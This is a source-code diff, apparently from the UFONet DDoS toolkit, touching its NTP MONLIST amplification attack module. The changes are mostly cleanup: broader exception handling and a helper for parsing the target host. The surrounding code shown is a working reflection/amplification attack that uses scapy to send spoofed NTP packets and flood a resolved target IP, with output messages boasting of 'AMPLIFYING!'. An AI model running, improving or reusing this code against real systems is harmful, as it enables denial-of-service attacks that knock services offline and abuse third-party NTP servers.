@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core._target import target_host_port
 import sys, random
 try:
     from scapy.all import *
@@ -42,23 +43,20 @@ def monlistize(ip, rounds):
                     try:
                         send(packet, verbose=0) # not using sr1 because non-replies are required
                         print(("[Info] [AI] [MONLIST] Broken NTP 'parsec' [{}]".format(p_num))+" IS INTERACTING WITH ["+str(j)+"] -> [AMPLIFYING!]")
-                    except:
+                    except Exception:
                         print(("[Info] [AI] [MONLIST] Broken NTP 'parsec' [{}]".format(p_num))+" HAS FAILED to interact with ["+str(j)+"] -> [PASSING!]")
-            except:
+            except Exception:
                 print("[Error] [AI] [MONLIST] Failed breaking NTP 'parsec' ["+str(n)+"]")
-    except:
+    except Exception:
         print("[Error] [AI] [MONLIST] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class MONLIST(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] NTP Amplification (MONLIST) is ready to broke: [" , rounds, "parsecs ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
+        target = target_host_port(target)[0]
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except Exception:
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -67,7 +65,7 @@ class MONLIST(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [MONLIST] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
